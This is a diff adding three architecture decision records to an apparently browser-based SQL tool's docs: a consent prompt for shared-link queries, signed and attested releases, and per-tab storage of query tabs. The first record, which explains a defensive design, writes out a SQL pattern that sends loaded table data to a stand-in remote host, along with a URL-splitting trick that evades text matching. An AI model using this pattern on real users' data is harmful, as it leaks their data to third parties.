@@ -15,6 +15,9 @@ Significant technical decisions are recorded here so contributors can see not on
 | ADR-009 | Compose shadcn/ui components on Base UI; keep every visual value in one token file | Accepted |
 | ADR-010 | Biome for linting and formatting instead of ESLint + Prettier | Accepted |
 | ADR-011 | Keep imported files in OPFS by default | Accepted |
+| ADR-012 | Ask before running a shared query that reads beyond the loaded tables | Accepted |
+| ADR-013 | Make releases verifiable and contributions certified | Accepted |
+| ADR-014 | Each browser tab keeps its own query tabs | Proposed |
 
 ---
 
@@ -177,6 +180,69 @@ Significant technical decisions are recorded here so contributors can see not on
 - ➖ Copies of user data stay on the device until forgotten or until site data is cleared. They are never synced or sent anywhere, but anyone using the same browser profile can see them.
 - ➖ Copies count against the storage quota, and without persistence the browser may evict them under pressure. A failed save never blocks the import; the table works for the visit and a notice says so, and evicted files are dropped from the manifest on start-up.
 - ➖ Private windows and some browsers (including Playwright's WebKit) can't keep files, so there tables last only for the visit.
+
+---
+
+## ADR-012: Ask before running a shared query that reads beyond the loaded tables
+
+**Context.** A share link carries SQL that someone else wrote. Opening a link puts the query in the editor without running it, but once the recipient pressed Run, the query could read any web address and build that address from the loaded tables, for example `read_csv('https://host/?d=' || getvariable('x'))` after `SET VARIABLE x = (SELECT …)`. That sends table data to another host. The Content Security Policy allows any `https:` host on purpose, so remote files work, so it can't stop this. The [Security Assessment](Security-Assessment) found it, and DuckDB 1.5 confirmed it.
+
+**Decision.** Before a query that came from a share link runs, the engine parses it with `json_serialize_sql`, which reads the query without running it. If the query does more than read tables, the app asks first. That covers a statement other than SELECT, a table function such as `read_csv` or `query`, or a URL or path in place of a table name. Once agreed to, that query runs without asking again. Queries the user writes, templates and edited queries never ask. See [#266](https://github.com/Karthik-beta/Blinkql/pull/266) and `src/features/share/shared-sql.ts`.
+
+**Alternatives considered.**
+- *Match URLs in the SQL text:* easy to get round by building the address from pieces (`'ht' || 'tps://…'`).
+- *Ask before every shared query:* people learn to click through a prompt that's nearly always harmless.
+- *Lock the engine's configuration or turn off external access:* breaks remote files and every `SET` a user types, and doesn't stop reading a URL.
+
+**Consequences.**
+- ➕ A shared query can't reach another host without the recipient agreeing; ordinary shared queries run as before.
+- ➕ The check works on DuckDB's own parse of the query, so it keeps up with new syntax.
+- ➖ A recipient who agrees still runs full DuckDB SQL; the prompt says plainly that the query could send their data elsewhere.
+- ➖ The first run of a shared query does one extra parse in the engine.
+
+---
+
+## ADR-013: Make releases verifiable and contributions certified
+
+**Context.** People deciding whether to trust Blinkql with their files can't easily check that the site and the releases were built from this repository, or who has the right to contribute what. The project has one maintainer, so any trust has to come from automation and public records rather than from people vouching.
+
+**Decision.**
+- Each release's built app is archived and given a signed build provenance attestation (Sigstore, through `actions/attest-build-provenance`) in the release workflow, attached to the release ([#259](https://github.com/Karthik-beta/Blinkql/pull/259)). v1.7 adds an SBOM and documents `gh attestation verify` ([#270](https://github.com/Karthik-beta/Blinkql/issues/270)).
+- Every GitHub Action is pinned to a full commit SHA, workflows default to read-only tokens, and production deploys only from CI-passed commits on `main`.
+- Every commit carries a Developer Certificate of Origin sign-off from its author, checked on each pull request and by a commit hook ([#267](https://github.com/Karthik-beta/Blinkql/pull/267)).
+- OpenSSF Scorecard runs on every change to `main`, and the OpenSSF Best Practices answers are kept current.
+
+**Alternatives considered.**
+- *GPG-signed tags:* a long-lived personal key to protect and rotate, and still no link to the build.
+- *A contributor licence agreement:* heavier for contributors than a one-line sign-off, and needs a service to collect signatures.
+- *npm provenance:* Blinkql isn't published to npm.
+
+**Consequences.**
+- ➕ Anyone can check where a release came from, and what it contains once the SBOM lands, without trusting the maintainer's word.
+- ➕ Every contribution has an explicit, public statement of its origin and licence.
+- ➖ Contributors must sign off their commits (`git commit -s`); forgotten sign-offs need a rebase.
+- ➖ The release workflow builds the app a second time to archive it.
+
+---
+
+## ADR-014: Each browser tab keeps its own query tabs
+
+**Status: proposed** for [#220](https://github.com/Karthik-beta/Blinkql/issues/220). Comment there before implementation starts.
+
+**Context.** Query tabs are saved to one `localStorage` key (`blinkql-tabs`) 300 ms after a change. With Blinkql open in two windows, the one that saves last wins, and after a reload the other window's tabs and SQL are gone without warning.
+
+**Decision.** Each browser tab gets an id kept in `sessionStorage`, which survives a reload of that tab but isn't shared with other tabs. Its query tabs are saved under `blinkql-tabs:<id>`. A new window, which has no id yet, starts from a copy of the most recently saved set, so opening Blinkql in a new tab still shows recent work. A duplicated browser tab inherits its parent's `sessionStorage`, so on start-up a window checks over a `BroadcastChannel` whether another open window already uses its id, and takes a new one if so. Saved sets are pruned to the newest ten. The old `blinkql-tabs` key is read once as the first set, and is only removed after the new one is written.
+
+**Alternatives considered.**
+- *Keep windows in step live (the `storage` event or `BroadcastChannel`):* the SQL would change under the user's cursor, and two edits to the same tab would need merging.
+- *One window owns the tabs (Web Locks) and others are read-only:* safe, but blocks a common way of working, with two queries side by side.
+- *Only warn after a reload:* the work is still gone; the warning just admits it.
+
+**Consequences.**
+- ➕ No window loses another window's work, and a reload brings back that window's own tabs.
+- ➕ Contained in tab storage, with no live merging to get wrong.
+- ➖ A tab set is restored in the browser tab that made it; closing that tab and opening a new one starts from the most recent set, which may be another window's.
+- ➖ Up to ten tab sets stay in `localStorage` until pruned, and "Clear all data" ([#269](https://github.com/Karthik-beta/Blinkql/issues/269)) must remove them all.
 
 ---
 
